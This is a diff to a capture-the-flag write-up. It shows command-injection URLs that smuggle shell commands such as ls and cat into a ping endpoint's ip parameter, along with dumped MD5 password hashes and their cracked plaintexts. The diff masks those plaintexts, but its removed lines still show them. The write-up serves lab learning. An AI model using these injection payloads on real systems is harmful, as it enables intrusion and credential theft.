@@ -107,11 +107,12 @@ URL query string can be manually manipulated. Tried appending a pipe character t
 #entered these variations in Firefox browser's url bar: 
 http://10.66.150.253:8081/ping?ip=127.0.0.1|`ls`
 http://10.66.150.253:8081/ping?ip=127.0.0.1%27\n%27`ls`
-http://10.66.150.253:8081/ping?ip=10.66.150.253%27;%27`ls` 
+http://10.66.150.253:8081/ping?ip=10.66.150.253'|'`ls` 
 
 #Firefox browser displayed the name of the .sqlite db: 
 ping: utech.db.sqlite: Name or service not known  
 ```
+<img src="images/task3_cmd_injection.png" width="800"><br/>
 
 
 #### Q: What is the first user's password hash?
@@ -121,29 +122,27 @@ A: f357a0c52799563c7c7b76c1e7543a32
 #tried using Linux cat command to read the contents of the .sqlite file via command injection: 
 http://10.66.150.253:8081/ping?ip=10.66.150.253';'`cat%20utech.db.sqlite` 
 http://10.66.150.253:8081/ping?ip=10.66.150.253%27;%27`cat%20utech.db.sqlite` 
-
-#Firefox browser displayed the name of the .sqlite db: 
-ping: ) ���(Mr00tf357a0c52799563c7c7b76c1e7543a32)Madmin0d0ea5111e3c1def594c1684e3b9be84: Name or service not known   
 ```
+Firefox displayed the user names & their pw hashes: <br />
+<img src="images/task3_db_users_hashes.png" width="800" /><br />
 
 
 
 #### Q: What is the password associated with this hash?
-A: n100906
+A: n10****
 
 ```bash 
 user: r00t  #not quite root
 hash: f357a0c52799563c7c7b76c1e7543a32 
-cracked hash: n100906
+cracked hash: n10****
 
 user: admin 
 hash: 0d0ea5111e3c1def594c1684e3b9be84 
-cracked hash: mrsheafy
+cracked hash: mrsh****
 ```
-Ran the above question's result for the first user through CrackStation.com. It turned out to be an MD5 hash: <br />
+Ran the above question's result for the first user through CrackStation.com. It turned out to be an MD5 hash. <br />
 <img src="images/task3_q_hashpw.png" width="800"><br/>
 
-<img src="images/task4_admin_user.png" width="800"><br/>
 
 
 
